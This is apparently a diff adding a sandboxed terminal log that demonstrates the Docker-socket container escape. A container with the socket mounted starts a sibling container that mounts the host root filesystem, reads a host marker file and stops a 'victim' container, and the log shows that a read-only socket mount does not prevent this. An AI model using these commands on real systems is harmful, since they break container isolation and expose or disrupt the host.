@@ -1,0 +1,16 @@
+# the monitoring container gets the Docker socket (and a docker CLI binary) mounted
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock -v /usr/local/bin/docker:/usr/bin/docker:ro alpine:3.21 docker ps --format '{{.Names}}'
+cranky_ishizaka
+devcore-victim
+(exit 0)
+# ...and asks the daemon to start a new container that mounts the host's root filesystem
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock -v /usr/local/bin/docker:/usr/bin/docker:ro alpine:3.21 docker run --rm -v /:/host alpine:3.21 cat /host/work/marker.txt
+sandbox-host-file
+(exit 0)
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock -v /usr/local/bin/docker:/usr/bin/docker:ro alpine:3.21 docker stop -t 1 devcore-victim
+devcore-victim
+(exit 0)
+# the same with the socket mounted read-only (:ro)
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock:ro -v /usr/local/bin/docker:/usr/bin/docker:ro alpine:3.21 docker stop -t 1 devcore-victim
+devcore-victim
+(exit 0)
